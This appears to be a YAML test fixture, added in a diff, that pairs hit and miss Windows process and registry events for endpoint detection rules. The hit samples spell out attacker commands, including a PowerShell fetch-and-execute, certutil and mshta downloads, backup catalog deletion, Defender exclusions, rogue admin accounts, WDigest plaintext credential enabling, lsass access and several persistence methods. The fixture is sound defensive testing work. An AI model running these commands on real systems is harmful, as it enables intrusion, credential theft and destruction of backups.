@@ -1,0 +1,95 @@
+# Event samples for testing rules. These are text only and are never run.
+# "hit" events must trigger exactly the named rule. "miss" events must trigger nothing.
+office-spawns-shell:
+  hit: { ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c dir' }
+  miss: { ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', Image: 'C:\Windows\splwow64.exe', CommandLine: 'splwow64.exe 8192' }
+run-box-download:
+  hit: { ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec /i https://example.test/a.msi' }
+  miss: { ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe', CommandLine: 'chrome.exe https://example.test/' }
+powershell-download-run:
+  hit: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell irm https://example.test/install.ps1 | iex' }
+  miss: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Invoke-WebRequest https://example.test/a.zip -OutFile a.zip' }
+powershell-encoded-hidden:
+  hit: { ParentImage: 'C:\Apps\tool.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -w hidden -enc ZQBjAGgAbwA=' }
+  miss: { ParentImage: 'C:\Apps\tool.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -NoProfile -ExecutionPolicy Bypass -File build.ps1' }
+mshta-remote:
+  hit: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta https://example.test/a' }
+  miss: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta "C:\Program Files\Printer\setup.hta"' }
+lolbin-download:
+  hit: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -urlcache -f https://example.test/a a' }
+  miss: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -hashfile setup.exe SHA256' }
+fake-system-name:
+  hit: { ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Users\a\AppData\Roaming\svchost.exe', CommandLine: 'svchost.exe' }
+  miss: { ParentImage: 'C:\Windows\System32\services.exe', Image: 'C:\WINDOWS\system32\svchost.exe', CommandLine: 'svchost.exe -k netsvcs' }
+double-extension:
+  hit: { ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Users\a\Desktop\Invoice.PDF.exe', CommandLine: 'Invoice.PDF.exe' }
+  miss: { ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Users\a\Desktop\pdf-reader.exe', CommandLine: 'pdf-reader.exe report.pdf' }
+shadow-copy-deletion:
+  hit: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\wbadmin.exe', CommandLine: 'wbadmin delete catalog -quiet' }
+  miss: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\vssadmin.exe', CommandLine: 'vssadmin list shadows' }
+defender-weakened:
+  hit: { ParentImage: 'C:\Apps\tool.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Add-MpPreference -ExclusionPath C:\Apps' }
+  miss: { ParentImage: 'C:\Apps\tool.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Get-MpPreference' }
+suspicious-task:
+  hit: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn Updater /tr C:\Users\Public\u.exe /sc onlogon' }
+  miss: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn Backup /tr "C:\Program Files\Backup\b.exe" /sc daily' }
+lsass-read:
+  hit: { SourceImage: 'C:\Users\a\Downloads\tool.exe', TargetImage: 'C:\Windows\System32\lsass.exe', GrantedAccess: '0x1410' }
+  miss: { SourceImage: 'C:\Users\a\AppData\Local\App\app.exe', TargetImage: 'C:\Windows\System32\lsass.exe', GrantedAccess: '0x1000' }
+remote-thread-user-folder:
+  hit: { SourceImage: 'C:\Users\a\AppData\Local\Temp\x.exe', TargetImage: 'C:\Windows\System32\notepad.exe' }
+  miss: { SourceImage: 'C:\Windows\System32\csrss.exe', TargetImage: 'C:\Windows\System32\cmd.exe' }
+process-tampering:
+  hit: { Image: 'C:\Users\a\AppData\Roaming\x.exe', Type: 'Image is replaced' }
+  miss: { Image: 'C:\Program Files\Mozilla Firefox\firefox.exe', Type: 'Image is replaced' }
+autostart-registry:
+  hit: { Image: 'C:\Windows\System32\reg.exe', TargetObject: 'HKU\S-1-5-21\Software\Microsoft\Windows\CurrentVersion\Run\Updater', Details: 'C:\Users\a\AppData\Local\Temp\u.exe' }
+  miss: { Image: 'C:\Windows\System32\reg.exe', TargetObject: 'HKU\S-1-5-21\Software\Microsoft\Windows\CurrentVersion\Run\OneDrive', Details: '"C:\Program Files\Microsoft OneDrive\OneDrive.exe" /background' }
+startup-folder-script:
+  hit: { Image: 'C:\Windows\explorer.exe', TargetFilename: 'C:\Users\a\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\u.vbs' }
+  miss: { Image: 'C:\Windows\explorer.exe', TargetFilename: 'C:\Users\a\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\Notes.lnk' }
+temp-folder-program:
+  hit: { ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Users\a\Downloads\setup.exe', CommandLine: 'setup.exe' }
+  miss: { ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Program Files\App\app.exe', CommandLine: 'app.exe C:\Users\a\Downloads\x.txt' }
+temp-parent-shell:
+  hit: { ParentImage: 'C:\Users\a\AppData\Local\Temp\is-1\setup.tmp', Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c ver' }
+  miss: { ParentImage: 'C:\Program Files\App\app.exe', Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c ver' }
+system-lookup:
+  hit: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\whoami.exe', CommandLine: 'whoami /all' }
+  miss: { ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\hostname.exe', CommandLine: 'hostname' }
+downloaded-script:
+  hit: { ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript C:\Users\a\Downloads\invoice.js' }
+  miss: { ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript C:\Tools\backup.js' }
+renamed-windows-tool:
+  hit: { OriginalFileName: 'Cmd.Exe', Image: 'C:\Users\a\AppData\Roaming\notes.exe', CommandLine: 'notes.exe /c dir' }
+  miss: { OriginalFileName: 'PowerShell.EXE', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell' }
+recovery-disabled:
+  hit: { Image: 'C:\Windows\System32\bcdedit.exe', CommandLine: 'bcdedit /set {default} recoveryenabled no' }
+  miss: { Image: 'C:\Windows\System32\bcdedit.exe', CommandLine: 'bcdedit /set {default} recoveryenabled yes' }
+new-administrator:
+  hit: { Image: 'C:\Windows\System32\net1.exe', CommandLine: 'net1 localgroup Administrators helper /add' }
+  miss: { Image: 'C:\Windows\System32\net1.exe', CommandLine: 'net1 localgroup Administrators' }
+new-account:
+  hit: { Image: 'C:\Windows\System32\net1.exe', CommandLine: 'net1 user helper secret /add' }
+  miss: { Image: 'C:\Windows\System32\net1.exe', CommandLine: 'net1 user helper' }
+plain-text-passwords:
+  hit: { Image: 'C:\Windows\System32\reg.exe', TargetObject: 'HKLM\System\CurrentControlSet\Control\SecurityProviders\WDigest\UseLogonCredential', Details: 'DWORD (0x00000001)' }
+  miss: { Image: 'C:\Windows\System32\reg.exe', TargetObject: 'HKLM\System\CurrentControlSet\Control\SecurityProviders\WDigest\UseLogonCredential', Details: 'DWORD (0x00000000)' }
+sign-in-program:
+  hit: { Image: 'C:\Windows\System32\reg.exe', TargetObject: 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\Shell', Details: 'explorer.exe, C:\ProgramData\a.exe' }
+  miss: { Image: 'C:\Windows\System32\winlogon.exe', TargetObject: 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\Shell', Details: 'explorer.exe' }
+wmi-autostart:
+  hit: { Operation: 'Created', User: 'PC\a', Name: 'Updater', Type: 'Command Line', Destination: 'C:\ProgramData\a.exe' }
+  miss: { Operation: 'Deleted', User: 'PC\a', Name: 'Updater', Type: 'Command Line', Destination: 'C:\ProgramData\a.exe' }
+service-runs-script:
+  hit: { Image: 'C:\Windows\System32\services.exe', TargetObject: 'HKLM\System\CurrentControlSet\Services\Updater\ImagePath', Details: 'powershell.exe -File C:\ProgramData\a.ps1' }
+  miss: { Image: 'C:\Windows\System32\services.exe', TargetObject: 'HKLM\System\CurrentControlSet\Services\Sensor\ImagePath', Details: '\??\C:\Users\a\AppData\Local\Temp\Sensor.sys' }
+script-through-windows-tool:
+  hit: { Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s C:\Temp\a.sct scrobj.dll' }
+  miss: { Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s "C:\Program Files\App\shell.dll"' }
+memory-dump:
+  hit: { Image: 'C:\Windows\System32\rdrleakdiag.exe', CommandLine: 'rdrleakdiag /p 700 /o C:\Temp /fullmemdmp /wait 1' }
+  miss: { Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32 shell32.dll,Control_RunDLL' }
+download-then-run:
+  hit: { Image: 'C:\Windows\System32\bitsadmin.exe', CommandLine: 'bitsadmin /setnotifycmdline job C:\ProgramData\a.exe NULL' }
+  miss: { Image: 'C:\Windows\System32\bitsadmin.exe', CommandLine: 'bitsadmin /list' }
